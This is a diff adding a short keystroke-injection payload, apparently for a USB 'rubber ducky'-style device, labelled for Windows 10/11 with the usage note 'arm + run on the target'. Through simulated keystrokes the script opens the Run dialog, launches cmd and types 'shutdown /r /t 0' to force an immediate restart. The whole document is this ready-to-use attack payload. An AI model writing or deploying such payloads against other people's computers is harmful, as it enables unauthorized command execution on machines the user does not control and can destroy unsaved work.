@@ -1,0 +1,12 @@
+REM TITLE: Restarts the PC immediately
+REM OS: Windows 10/11
+REM RISK: medium - changes power state
+REM REQUIRES: Run dialog + cmd
+REM USAGE: arm + run on the target
+DELAY 700
+GUI r
+DELAY 800
+STRING cmd
+ENTER
+DELAY 1200
+STRINGLN shutdown /r /t 0
